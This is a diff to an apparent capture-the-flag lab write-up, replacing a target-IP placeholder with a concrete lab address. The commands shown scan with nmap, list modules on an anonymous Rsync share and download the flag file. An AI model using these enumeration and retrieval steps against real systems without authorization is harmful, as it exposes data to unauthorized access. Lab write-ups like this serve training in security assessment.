@@ -15,7 +15,7 @@ The target was running an Rsync daemon with an anonymous, unauthenticated share.
 The initial Nmap scan reported the host as down:
 
 ```bash
-nmap -sV -sC <target-ip>
+nmap -sV -sC 10.129.7.95
 # Note: Host seems down. If it is really up, but blocking our ping probes, try -Pn
 ```
 
@@ -36,7 +36,7 @@ nmap -sV -sC -Pn <target-ip>
 Rsync on port 873 can expose "modules" (shares). I listed the available shares using the `--list-only` option and the `rsync://` URL format:
 
 ```bash
-rsync --list-only rsync://<target-ip>/
+rsync --list-only rsync://10.129.7.95/
 ```
 
 **Finding:** one share was exposed:
@@ -60,7 +60,7 @@ rsync --list-only rsync://<target-ip>/public
 Since the share allowed anonymous access, I downloaded the flag file directly to my machine (the `.` means "save to the current directory"):
 
 ```bash
-rsync rsync://<target-ip>/public/flag.txt .
+rsync rsync://10.129.7.95/public/flag.txt .
 ```
 
 Then read it locally:
